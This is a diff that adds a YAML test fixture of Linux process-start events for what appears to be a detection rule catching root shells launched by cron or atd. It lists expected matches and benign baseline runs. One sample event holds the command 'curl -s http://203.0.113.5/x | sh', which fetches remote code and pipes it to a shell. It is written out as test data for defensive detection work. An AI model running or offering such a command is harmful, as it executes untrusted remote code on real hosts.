@@ -1,0 +1,221 @@
+docs:
+- id: curl-sh
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: root}
+    process:
+      executable: /bin/sh
+      name: sh
+      command_line: curl -s http://203.0.113.5/x | sh
+      parent: {name: cron}
+  match: true
+- id: at
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: root}
+    process:
+      executable: /bin/sh
+      name: sh
+      command_line: /tmp/a.sh
+      parent: {name: atd}
+  match: true
+- id: backup
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: root}
+    process:
+      executable: /bin/sh
+      name: sh
+      command_line: /usr/local/bin/backup.sh
+      parent: {name: cron}
+  match: true
+- id: backup-h0
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: root}
+    process:
+      executable: /bin/sh
+      name: sh
+      command_line: /usr/local/bin/backup.sh
+      parent: {name: cron}
+    '@timestamp': '2025-12-05T00:00:00Z'
+- id: backup-h1
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: root}
+    process:
+      executable: /bin/sh
+      name: sh
+      command_line: /usr/local/bin/backup.sh
+      parent: {name: cron}
+    '@timestamp': '2025-12-05T03:00:00Z'
+- id: backup-h2
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: root}
+    process:
+      executable: /bin/sh
+      name: sh
+      command_line: /usr/local/bin/backup.sh
+      parent: {name: cron}
+    '@timestamp': '2025-12-05T06:00:00Z'
+- id: backup-h3
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: root}
+    process:
+      executable: /bin/sh
+      name: sh
+      command_line: /usr/local/bin/backup.sh
+      parent: {name: cron}
+    '@timestamp': '2025-12-05T09:00:00Z'
+- id: backup-h4
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: root}
+    process:
+      executable: /bin/sh
+      name: sh
+      command_line: /usr/local/bin/backup.sh
+      parent: {name: cron}
+    '@timestamp': '2025-12-05T12:00:00Z'
+- id: backup-h5
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: root}
+    process:
+      executable: /bin/sh
+      name: sh
+      command_line: /usr/local/bin/backup.sh
+      parent: {name: cron}
+    '@timestamp': '2025-12-05T15:00:00Z'
+- id: rare-hist
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: root}
+    process:
+      executable: /bin/sh
+      name: sh
+      command_line: /usr/local/bin/report.sh
+      parent: {name: cron}
+  match: true
+- id: rare-hist-h0
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: root}
+    process:
+      executable: /bin/sh
+      name: sh
+      command_line: /usr/local/bin/report.sh
+      parent: {name: cron}
+    '@timestamp': '2025-12-05T00:00:00Z'
+- id: rare-hist-h1
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: root}
+    process:
+      executable: /bin/sh
+      name: sh
+      command_line: /usr/local/bin/report.sh
+      parent: {name: cron}
+    '@timestamp': '2025-12-05T03:00:00Z'
+- id: rare-hist-h2
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: root}
+    process:
+      executable: /bin/sh
+      name: sh
+      command_line: /usr/local/bin/report.sh
+      parent: {name: cron}
+    '@timestamp': '2025-12-05T06:00:00Z'
+- id: rare-hist-h3
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: root}
+    process:
+      executable: /bin/sh
+      name: sh
+      command_line: /usr/local/bin/report.sh
+      parent: {name: cron}
+    '@timestamp': '2025-12-05T09:00:00Z'
+- id: rare-hist-h4
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: root}
+    process:
+      executable: /bin/sh
+      name: sh
+      command_line: /usr/local/bin/report.sh
+      parent: {name: cron}
+    '@timestamp': '2025-12-05T12:00:00Z'
+- id: sshd-child
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: root}
+    process:
+      executable: /bin/sh
+      name: sh
+      command_line: curl x
+      parent: {name: sshd}
+- id: not-start
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: end}
+    user: {name: root}
+    process:
+      executable: /bin/sh
+      name: sh
+      command_line: curl y
+      parent: {name: cron}
+matches: 3
